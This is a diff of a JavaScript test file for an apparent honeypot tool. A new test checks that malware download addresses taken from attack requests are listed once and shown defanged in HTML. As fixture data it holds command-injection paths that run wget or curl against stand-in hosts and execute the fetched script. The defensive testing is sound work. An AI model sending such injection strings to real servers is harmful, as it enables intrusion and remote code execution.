@@ -8,7 +8,7 @@ import { withLabyrinth } from "../src/index.js";
 import { payloadOf, wholeOf } from "../src/cut.js";
 import { KINDS, kindIn } from "../src/attacks.js";
 import { CVES, explain } from "../src/explain.js";
-import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayload, readPayloads, shownSafely } from "../src/payloads.js";
+import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayload, readPayloads, readSources, readNewer, mostSince, drawSources, shownSafely } from "../src/payloads.js";
 
 function d1() {
   const db = new DatabaseSync(":memory:");
@@ -382,4 +382,20 @@ test("nothing takes long, whatever is sent", async () => {
 
 test("every kind has its words", () => {
   for (const [id, k] of Object.entries(KINDS)) assert.ok(k.name && k.to && /^T\d{4}(\.\d{3})?$/.test(k.attck) && k.how.endsWith("."), id);
+});
+
+test("every address malware is loaded from is listed once, and none can be opened", async () => {
+  forgetPayloads();
+  const e = env();
+  for (const [path, ip] of [["/a.php?x=;wget+http://192.0.2.7:81/bins/a.sh", 1], ["/b.php?y=;cd+/tmp;wget+http://192.0.2.7:81/bins/a.sh;sh+a.sh", 2], ["/a.php?x=;curl+http://files.bad.example/b", 3], ["/a.php?x=;id", 4]]) await visit(ask(path, { headers: { "cf-connecting-ip": `203.0.113.${ip}` } }), e);
+  const sources = await readSources(e);
+  assert.deepEqual(sources.map((s) => [s.host, s.port, s.path, s.ids.length]).sort(), [["192.0.2.7", 81, "/bins/a.sh", 2], ["files.bad.example", 0, "/b", 1]]);
+  const html = drawSources(sources, sources.flatMap((s) => s.ids.map((id, i) => ({ id, ip: `203.0.113.${i}`, n: 2, last: 5 }))));
+  assert.match(html, /<code>192\.0\.2\[\.\]7:81\/bins\/a\.sh<\/code>/);
+  assert.match(html, /files\.bad\[\.\]example/);
+  assert.ok(!html.includes("http://") && html.includes("labyrinth-malware-sources"));
+  assert.equal(drawSources([], []), "");
+  assert.equal(await mostSince(e, 0), "Command in a field");
+  assert.deepEqual([await mostSince(e, 9e9), (await readNewer(e, 1)).length, (await readNewer(e, 9e9)).length], ["", 4, 0]);
+  assert.deepEqual(await readSources({ LABYRINTH_DB: d1() }), [], "no table yet");
 });
